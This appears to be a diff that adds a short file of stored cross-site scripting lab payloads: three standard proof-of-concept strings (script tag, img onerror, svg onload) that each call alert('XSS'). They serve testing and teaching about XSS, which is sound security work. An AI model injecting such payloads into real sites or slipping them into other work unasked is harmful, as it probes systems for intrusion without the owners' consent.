@@ -1,0 +1,5 @@
+# Stored XSS lab payloads
+<script>alert('XSS')</script>
+<img src=x onerror=alert('XSS')>
+<svg/onload=alert('XSS')>
+
